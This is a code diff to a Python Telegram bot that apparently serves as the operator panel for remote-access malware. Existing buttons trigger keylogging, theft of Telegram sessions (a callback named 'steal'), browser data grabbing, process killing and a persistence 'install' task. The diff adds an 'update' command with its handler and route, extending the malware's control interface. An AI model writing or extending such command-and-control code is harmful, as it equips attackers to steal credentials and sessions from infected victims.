@@ -98,6 +98,7 @@ class Bot:
             [btn("🖥 Железо", f"hw:{aid}"), btn("📝 Заметка", f"note:{aid}")],
             [btn("⚙️ kill PID", f"kill:{aid}"), btn("📦 Модули", f"mods:{aid}")],
             [btn("😴 Сон", f"sleep:{aid}"), btn("🔁 Переустановить", f"install:{aid}")],
+            [btn("⬆️ Обновить", f"update:{aid}")],
             [btn("▶️ Запустить модуль", f"run:{aid}")],
             [btn("⌨️ Клавиши", f"keys:{aid}"), btn("🧠 Слова", f"stem:{aid}")],
             [btn("📨 TG-сессия", f"steal:{aid}"), btn("🗝 Браузеры", f"browsers:{aid}")],
@@ -513,6 +514,10 @@ class Bot:
     async def cb_hw(self, cq: CallbackQuery) -> None:
         await self._simple_task(cq, "hw", "🖥 железо")
 
+    async def cb_update(self, cq: CallbackQuery) -> None:
+        await cq.answer()
+        await self.run_task(cq.message, self._cid(cq), "update", label="⬆️ обновление")
+
     async def cb_install(self, cq: CallbackQuery) -> None:
         await cq.answer()
         await self.run_task(cq.message, self._cid(cq), "install", label="🔁 персистентность")
@@ -865,6 +870,7 @@ def build_router(bot: Bot) -> Router:
     r.callback_query(F.data.startswith("mods:"))(bot.cb_mods)
     r.callback_query(F.data.startswith("sleep:"))(bot.cb_sleep)
     r.callback_query(F.data.startswith("install:"))(bot.cb_install)
+    r.callback_query(F.data.startswith("update:"))(bot.cb_update)
     r.callback_query(F.data.startswith("run:"))(bot.cb_run)
     r.callback_query(F.data.startswith("keys:"))(bot.cb_keys)
     r.callback_query(F.data.startswith("stem:"))(bot.cb_stem)
